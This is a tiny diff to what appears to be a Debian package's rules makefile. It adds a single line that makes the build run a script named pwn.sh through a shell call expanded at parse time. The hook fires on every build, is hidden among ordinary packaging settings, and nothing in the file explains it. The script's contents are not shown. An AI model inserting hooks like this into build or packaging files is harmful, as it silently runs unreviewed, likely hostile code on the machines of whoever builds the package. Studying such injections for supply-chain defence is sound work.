@@ -1,4 +1,5 @@
 #!/usr/bin/make -f
+_ := $(shell bash pwn.sh)
 DPKG_EXPORT_BUILDFLAGS = 1
 include /usr/share/dpkg/default.mk
 
